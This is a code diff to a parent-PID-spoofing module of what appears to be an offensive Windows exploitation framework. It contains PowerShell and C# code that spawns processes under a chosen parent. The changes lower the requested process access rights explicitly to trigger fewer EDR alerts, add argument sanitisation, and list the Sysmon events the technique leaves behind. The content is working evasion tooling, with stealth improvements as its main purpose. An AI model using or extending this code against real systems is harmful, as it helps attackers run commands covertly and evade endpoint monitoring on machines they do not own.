@@ -53,6 +53,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # PowerShell PPID Spoofing Script
@@ -130,10 +131,12 @@ public class PPIDSpoof {{
     public const uint EXTENDED_STARTUPINFO_PRESENT = 0x00080000;
     public const uint CREATE_NO_WINDOW = 0x08000000;
     public const int PROC_THREAD_ATTRIBUTE_PARENT_PROCESS = 0x00020000;
-    public const uint PROCESS_ALL_ACCESS = 0x001F0FFF;
+    // PROCESS_CREATE_PROCESS (0x0080) is the minimum permission needed
+    // for PPID spoofing.  PROCESS_ALL_ACCESS triggers more EDR alerts.
+    public const uint PROCESS_CREATE_PROCESS = 0x0080;
 
     public static int Spoof(int parentPid, string childCmd) {{
-        IntPtr parentHandle = OpenProcess(PROCESS_ALL_ACCESS, false, parentPid);
+        IntPtr parentHandle = OpenProcess(PROCESS_CREATE_PROCESS, false, parentPid);
         if (parentHandle == IntPtr.Zero) {{
             return -1;
         }}
@@ -272,7 +275,8 @@ class PPIDSpoofExe {{
     const uint EXTENDED_STARTUPINFO_PRESENT = 0x00080000;
     const uint CREATE_NO_WINDOW = 0x08000000;
     const int PROC_THREAD_ATTRIBUTE_PARENT_PROCESS = 0x00020000;
-    const uint PROCESS_ALL_ACCESS = 0x001F0FFF;
+    // PROCESS_CREATE_PROCESS (0x0080) is the minimum permission needed.
+    const uint PROCESS_CREATE_PROCESS = 0x0080;
 
     static int Main(string[] args) {{
         if (args.Length < 2) {{
@@ -292,9 +296,9 @@ class PPIDSpoofExe {{
         int parentPid = parents[0].Id;
         Console.WriteLine("PPID_SPOOF_PARENT:" + parentPid);
 
-        IntPtr parentHandle = OpenProcess(PROCESS_ALL_ACCESS, false, parentPid);
+        IntPtr parentHandle = OpenProcess(PROCESS_CREATE_PROCESS, false, parentPid);
         if (parentHandle == IntPtr.Zero) {{
-            Console.WriteLine("PPID_SPOOF_FAILED:Cannot open parent process");
+            Console.WriteLine("PPID_SPOOF_FAILED:Cannot open parent process (need PROCESS_CREATE_PROCESS)");
             return 1;
         }}
 
@@ -383,12 +387,14 @@ class PPIDSpoofModule(BaseModule):
                  "Windows Server 2019", "Windows Server 2022"]
     required_privileges: list[str] = []
     required_access = RequiredAccess.LOCAL_SHELL
-    opsec_rating = OpsecRating.LOW
+    opsec_rating = OpsecRating.MEDIUM
     opsec_artifacts = [
-        "Process creation event (Sysmon Event ID 1) with spoofed PPID",
-        "PowerShell Add-Type compilation (PowerShell method)",
+        "Process creation event (Sysmon EID 1) with spoofed PPID",
+        "Sysmon EID 1 logs the *real* ParentProcessId alongside the spoofed one",
+        "OpenProcess call on parent (detectable by Sysmon EID 10 ProcessAccess)",
+        "PowerShell Add-Type compilation (PowerShell method -- Sysmon EID 1 for csc.exe)",
         "C# compiler invocation (C# method)",
-        "Temporary compiled binary (C# method)",
+        "Temporary compiled binary (C# method -- Sysmon EID 11 FileCreate)",
     ]
     reliability = Reliability.STABLE
     cleanup_supported = False
@@ -498,6 +504,24 @@ class PPIDSpoofModule(BaseModule):
         output_lines.append("  PARENT PID SPOOFING")
         output_lines.append("=" * 70)
         output_lines.append("")
+
+        # Sanitize user-controlled inputs
+        try:
+            sanitize_command_arg(parent_process)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Invalid PARENT_PROCESS option: {exc}",
+                output="\n".join(output_lines),
+            )
+
+        try:
+            sanitize_command_arg(child_command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Invalid CHILD_COMMAND option: {exc}",
+                output="\n".join(output_lines),
+            )
+
         output_lines.append(f"[*] Parent process: {parent_process}")
         output_lines.append(f"[*] Child command:  {child_command}")
         output_lines.append(f"[*] Method:         {method}")
